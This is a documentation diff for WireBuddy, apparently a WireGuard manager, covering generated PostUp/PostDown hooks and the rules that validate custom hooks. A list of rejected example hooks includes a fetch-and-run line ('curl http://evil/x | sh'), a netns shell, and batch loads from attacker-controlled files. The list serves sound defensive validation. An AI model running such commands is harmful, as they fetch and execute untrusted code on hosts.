@@ -53,6 +53,28 @@ When no custom `PostUp`/`PostDown` hooks are supplied, WireBuddy detects the
 host's default outbound interface and generates iptables rules for masquerading,
 forwarding, and DNS access.
 
+Generated hooks follow the interface: while you have not edited them, changing
+the IPv4 or IPv6 address regenerates them for the new subnet. A hook you set
+yourself is never overwritten. If you set only `post_up` or only `post_down` on
+creation, the other hook stays empty and no default rules are added. Hooks of
+interfaces created before this behaviour count as generated only when they match
+the defaults exactly. Sending `post_up` or `post_down` explicitly empty (`""` or
+`null`) counts as a custom hook: the interface is created without default rules.
+Only omitting both fields generates the defaults.
+
+An edit applies to the running interface on the next restart. `wg-quick down`
+(stop, restart, delete) runs the hooks from a copy of the configuration that was
+applied at the last start, kept in `/etc/wireguard/.applied/<name>.conf`, so
+rules from before the edit are removed. The copy is deleted after a successful
+stop. It is local to this host and not part of a backup.
+If `wg-quick up` fails or times out, WireBuddy checks whether the interface is
+running: if so, the new copy is kept so that a later stop removes the new rules;
+if not, the copy is discarded. The copy survives an app restart while the
+interface keeps running, because startup skips running interfaces and leaves
+their copy untouched. A restore replaces the database only and does not touch the
+copies. Nodes keep the same copy in their own `WG_CONFIG_DIR/.applied/` and use it
+the same way, so a changed default route cannot leave rules behind.
+
 ### Custom hook validation
 
 Custom hooks are supported by the interface API, but `wg-quick` runs them
@@ -65,6 +87,9 @@ or written to a config file. A hook must satisfy **all** of the following:
   `(`, `)`, `{`, `}`, `[`, `]`, `!`, `*`, `?`, quotes, tabs, or newlines.
 - No sub-commands that can launch another program: `netns exec`, `-f`,
   `--file`, `-c`, `--command`, `xargs`, `exec`, `eval`, `source`.
+- No file or batch options on `ip` and `nft`, which load further commands
+  unchecked: `-b`/`-batch`/`--batch`, `--file=PATH` and short-option bundles
+  containing `f` such as `-nf`.
 - No `..` path traversal and no references to `/etc/passwd` or `/etc/shadow`.
 
 Rejected hooks return `422` with the offending command. Examples that are
@@ -75,6 +100,7 @@ ip link show && curl http://evil/x | sh
 iptables -L | some-command
 ip netns exec ns /bin/sh
 nft -f /tmp/attacker-controlled
+ip -batch /tmp/attacker-controlled
 ```
 
 !!! warning
